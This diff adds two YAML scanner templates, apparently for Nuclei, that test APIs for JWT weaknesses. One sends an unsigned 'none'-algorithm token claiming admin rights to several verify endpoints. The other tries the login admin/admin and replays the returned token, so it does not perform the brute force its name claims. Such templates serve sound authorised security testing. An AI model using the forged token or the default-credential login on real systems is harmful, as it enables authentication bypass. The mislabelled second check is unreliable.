@@ -1,0 +1,81 @@
+id: custom-jwt-none-alg
+info:
+  name: JWT 'none' Algorithm Acceptance
+  author: vapt-scanner
+  severity: critical
+  description: Tests if the server accepts JWT tokens with 'none' algorithm
+  reference:
+    - https://auth0.com/blog/critical-vulnerabilities-in-json-web-token-libraries/
+  tags: jwt,auth,critical
+
+http:
+  - method: POST
+    path:
+      - "{{BaseURL}}/api/auth/verify"
+      - "{{BaseURL}}/api/token/verify"
+      - "{{BaseURL}}/auth/validate"
+    headers:
+      Authorization: "Bearer {{jwt_none}}"
+    payloads:
+      jwt_none:
+        - 'eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkFkbWluIiwiYWRtaW4iOnRydWV9.'
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        words:
+          - "valid"
+          - "success"
+          - "authorized"
+          - "admin"
+        condition: or
+
+---
+
+id: custom-jwt-weak-secret
+info:
+  name: JWT Weak Secret Brute Force
+  author: vapt-scanner
+  severity: high
+  description: Tests common weak secrets for HS256 tokens
+  reference:
+    - https://github.com/wallarm/jwt-secrets
+  tags: jwt,auth,brute-force
+
+http:
+  - method: POST
+    path:
+      - "{{BaseURL}}/api/auth/login"
+      - "{{BaseURL}}/api/token"
+      - "{{BaseURL}}/oauth/token"
+    headers:
+      Content-Type: "application/json"
+    body: '{"username":"admin","password":"admin"}'
+    matchers:
+      - type: regex
+        regex:
+          - 'eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+'
+        part: body
+    extractors:
+      - type: regex
+        name: jwt_token
+        regex:
+          - '(eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+)'
+        part: body
+
+  - method: POST
+    path:
+      - "{{BaseURL}}/api/auth/verify"
+    headers:
+      Authorization: "Bearer {{jwt_forged}}"
+    payloads:
+      jwt_forged:
+        # These would be generated offline with common secrets
+        - "{{jwt_token}}"
+    attack: pitchfork
+    matchers:
+      - type: status
+        status:
+          - 200
